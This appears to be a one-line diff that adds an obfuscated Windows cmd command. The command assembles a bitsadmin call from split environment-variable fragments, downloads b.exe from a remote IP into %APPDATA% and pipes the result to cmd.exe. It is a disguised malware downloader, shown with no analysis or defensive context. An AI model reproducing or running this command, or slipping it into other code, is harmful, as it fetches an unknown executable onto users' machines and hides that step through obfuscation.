@@ -1,0 +1,1 @@
+cmd /C"set 2zE=oa&&set Uq1=tp://192.0.2&&set cA=ob /downl&&set 2p=.15/b.exe %APPDATA%&&set AOb=riority high ht&&set Utm=tsad&&set KQ=bi&&set l9Gd=min /tran&&set XHJF=d /p&&set Vew=\b.exe&&set fW=sfer j&&call set XJk=%KQ%%Utm%%l9Gd%%fW%%cA%%2zE%%XHJF%%AOb%%Uq1%%2p%%Vew%&&call echo %XJk%"|cmd.exe
